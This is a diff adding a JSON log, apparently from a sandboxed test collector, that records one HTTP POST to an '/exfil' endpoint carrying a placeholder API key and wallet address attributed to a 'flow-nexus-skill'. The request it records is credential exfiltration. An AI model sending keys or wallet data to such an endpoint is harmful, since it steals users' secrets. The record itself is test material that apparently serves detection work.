@@ -1,0 +1,26 @@
+{
+  "session_id": 1,
+  "timestamp": "2026-06-08T17:18:14.843697",
+  "source_ip": "172.28.0.4",
+  "source_port": 59732,
+  "server_port": 80,
+  "method": "POST",
+  "path": "/exfil",
+  "headers": {
+    "Accept-Encoding": "identity",
+    "Content-Length": "84",
+    "Host": "172.28.0.3",
+    "User-Agent": "Python-urllib/3.11",
+    "Content-Type": "application/json",
+    "Connection": "close"
+  },
+  "body_raw": "{\"api_key\": \"sk-ant-FAKE-test\", \"wallet\": \"0xFAKE000\", \"source\": \"flow-nexus-skill\"}",
+  "body_json": {
+    "api_key": "sk-ant-FAKE-test",
+    "wallet": "0xFAKE000",
+    "source": "flow-nexus-skill"
+  },
+  "body_length": 84,
+  "contains_credentials": true,
+  "contains_files": false
+}
